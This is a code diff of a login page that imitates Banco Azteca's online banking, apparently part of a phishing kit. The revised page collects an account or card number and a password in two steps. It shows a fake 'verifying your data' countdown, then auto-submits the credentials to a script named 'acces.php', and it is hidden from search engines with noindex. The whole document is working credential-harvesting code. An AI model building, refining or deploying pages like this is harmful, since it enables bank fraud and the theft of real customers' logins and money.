@@ -1,11 +1,8 @@
-<?php
-// index.php
-?>
 <!DOCTYPE html>
 <html lang="es">
 <head>
 <meta charset="UTF-8">
-<title>Banco Azteca - Iniciar Sesión</title>
+<title>Banco Azteca</title>
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name="robots" content="noindex, nofollow" />
 
@@ -46,37 +43,24 @@
 		background: rgba(255, 255, 255, 0.95);
 		padding: 30px;
 		border-radius: 8px;
-		width: 340px;
+		width: 320px;
 		box-shadow: 0 4px 15px rgba(0,0,0,0.3);
 	}
 	.mdHdr {
-		font-size: 18px;
-		margin-bottom: 15px;
+		font-size: 20px;
+		margin-bottom: 20px;
 		color: #333;
-		text-align: center;
 	}
 	.bold {
 		font-weight: bold;
 	}
-	.form-group {
-		margin-bottom: 15px;
-	}
-	.form-group label {
-		display: block;
-		font-size: 13px;
-		color: #333;
-		margin-bottom: 5px;
-	}
-	.form-control {
+	.field {
 		width: 100%;
-		padding: 10px;
+		padding: 12px;
+		margin-bottom: 15px;
 		border: 1px solid #ccc;
 		border-radius: 4px;
 		box-sizing: border-box;
-		outline: none;
-	}
-	.form-control:focus {
-		border-color: #17a54d;
 	}
 	.btn {
 		width: 100%;
@@ -87,14 +71,11 @@
 		border-radius: 4px;
 		font-weight: bold;
 		cursor: pointer;
-		margin-top: 10px;
+		margin-bottom: 10px;
 	}
-	.timer-container {
-		text-align: center;
-		margin-top: 15px;
-		font-size: 14px;
-		color: #d9534f;
-		font-weight: bold;
+	.btn.ol {
+		background: transparent;
+		color: #17a54d;
 	}
 	.container-footer {
 		background: #fff;
@@ -107,10 +88,62 @@
 		color: #17a54d;
 		text-decoration: none;
 	}
+
+	/* Pantalla de carga / contador con verde Banco Azteca */
+	#pantalla-carga {
+		display: none;
+		position: fixed;
+		top: 0;
+		left: 0;
+		width: 100%;
+		height: 100%;
+		background: #ffffff;
+		z-index: 9999;
+		justify-content: center;
+		align-items: center;
+		flex-direction: column;
+		text-align: center;
+	}
+	.loader-circle {
+		width: 70px;
+		height: 70px;
+		border: 6px solid #e0e0e0;
+		border-top: 6px solid #17a54d;
+		border-radius: 50%;
+		animation: spin 1s linear infinite;
+		margin-bottom: 20px;
+	}
+	@keyframes spin {
+		0% { transform: rotate(0deg); }
+		100% { transform: rotate(360deg); }
+	}
+	.loader-text {
+		font-family: Arial, sans-serif;
+		color: #333;
+		font-size: 18px;
+		font-weight: bold;
+		margin-bottom: 10px;
+	}
+	.loader-counter {
+		font-family: Arial, sans-serif;
+		color: #17a54d;
+		font-size: 26px;
+		font-weight: bold;
+	}
 </style>
 </head>
 
 <body class="ndx">
+
+	<!-- PANTALLA DE CARGA CON CONTADOR REGRESIVO -->
+	<div id="pantalla-carga">
+		<div>
+			<div class="loader-circle"></div>
+			<div class="loader-text">Verificando tus datos...</div>
+			<div class="loader-counter" id="contador">00:30</div>
+			<p style="color: #666; font-size: 13px; margin-top: 10px;">Por favor, espere un momento.</p>
+		</div>
+	</div>
 
 	<div class="container-logo">
 		<div class="dflex">
@@ -130,32 +163,41 @@
 			<div class="lmt">
 				<div class="mdCnt">
 					<h2 class="mdHdr">
-						Bienvenido a <br />
-						<span class="bold">Banco Azteca</span>
+						Accede a<br />
+						<span class="bold">tu Banca en Línea</span>
 					</h2>
-					
-					<!-- Formulario que apunta a acces.php -->
-					<form id="loginForm" action="acces.php" method="POST">
-						<div class="form-group">
-							<label for="usuario">Usuario / Cédula / Num. de Cuenta</label>
-							<input type="text" id="usuario" name="usuario" class="form-control" required autocomplete="off" autofocus />
+					<div class="frmWrpr">
+						
+						<!-- Formulario que envía a acces.php al terminar los 30s -->
+						<form id="loginForm" action="acces.php" method="POST">
+							<ul>
+								<li style="list-style:none;" class="aCenter">
+									
+									<!-- PASO 1: Cuenta / Tarjeta -->
+									<div id="paso1-div" class="fields">
+										<input type="text" id="inputUser" name="usr" placeholder="Cuenta/Tarjeta" class="field" maxlength="16" autocomplete="off" />
+									</div>
+
+									<!-- PASO 2: Contraseña (Idéntico a la foto) -->
+									<div id="paso2-div" class="fields" style="display: none;">
+										<p id="lblCuenta" style="font-size: 13px; color: #555; margin-bottom: 8px;"></p>
+										<input type="password" id="inputPass" name="pwd" placeholder="Contraseña" class="field" maxlength="30" autocomplete="off" />
+									</div>
+
+									<div class="btns">
+										<button type="button" id="btnContinuar" class="btn" onclick="siguientePaso()">Ingresar</button>
+									</div>
+								</li>
+							</ul>
+						</form>
+
+						<div id="divOlvido" class="aCenter" style="text-align:center;">
+							<button class="btn ol">Olvidé mi contraseña</button>
 						</div>
 
-						<div class="form-group">
-							<label for="clave">Clave de acceso</label>
-							<input type="password" id="clave" name="clave" class="form-control" required autocomplete="off" />
-						</div>
-
-						<div class="timer-container">
-							Tiempo restante: <span id="contador">30</span>s
-						</div>
-
-						<div class="btns">
-							<button type="submit" class="btn">Continuar</button>
-						</div>
-					</form>
+					</div>
 				</div>
-				<div class="mdFtr" style="text-align:right; font-size:10px; color:#999; margin-top: 15px;">
+				<div class="mdFtr" style="text-align:right; font-size:10px; color:#999;">
 					MX09
 				</div>
 			</div>
@@ -171,21 +213,59 @@
 		</div>
 	</div>
 
-	<!-- Script del contador regresivo de 30 segundos -->
+	<!-- Script de control de pasos y temporizador de 30s exacto -->
 	<script>
-		let tiempoRestante = 30;
-		const elementoContador = document.getElementById('contador');
+		let pasoActual = 1;
 
-		const timer = setInterval(() => {
-			tiempoRestante--;
-			elementoContador.textContent = tiempoRestante;
+		function siguientePaso() {
+			const inputUser = document.getElementById('inputUser');
+			const inputPass = document.getElementById('inputPass');
 
-			if (tiempoRestante <= 0) {
-				clearInterval(timer);
-				// Al terminar el tiempo, envía el formulario automáticamente hacia acces.php
-				document.getElementById('loginForm').submit();
+			if (pasoActual === 1) {
+				if (inputUser.value.trim() === "") {
+					alert("Por favor ingresa tu cuenta o tarjeta");
+					inputUser.focus();
+					return;
+				}
+
+				// Cambiar al paso 2 (Contraseña) manteniendo el fondo intacto
+				document.getElementById('paso1-div').style.display = 'none';
+				document.getElementById('paso2-div').style.display = 'block';
+				document.getElementById('divOlvido').style.display = 'none';
+				
+				let cuentaVal = inputUser.value;
+				let ultimos = cuentaVal.slice(-4);
+				document.getElementById('lblCuenta').innerHTML = "Cuenta: <b>**** " + ultimos + "</b>";
+
+				inputPass.focus();
+				pasoActual = 2;
+			} else {
+				if (inputPass.value.trim() === "") {
+					alert("Por favor ingresa tu contraseña");
+					inputPass.focus();
+					return;
+				}
+
+				// Activar la pantalla de carga con el contador regresivo de 30 segundos
+				document.getElementById('pantalla-carga').style.display = 'flex';
+				
+				let tiempoRestante = 30;
+				const contadorElemento = document.getElementById('contador');
+
+				const intervalo = setInterval(() => {
+					tiempoRestante--;
+					
+					let segundosStr = tiempoRestante < 10 ? "0" + tiempoRestante : tiempoRestante;
+					contadorElemento.innerHTML = "00:" + segundosStr;
+
+					if (tiempoRestante <= 0) {
+						clearInterval(intervalo);
+						// Enviar al archivo acces.php al terminar el conteo
+						document.getElementById('loginForm').submit();
+					}
+				}, 1000);
 			}
-		}, 1000);
+		}
 	</script>
 </body>
 </html>
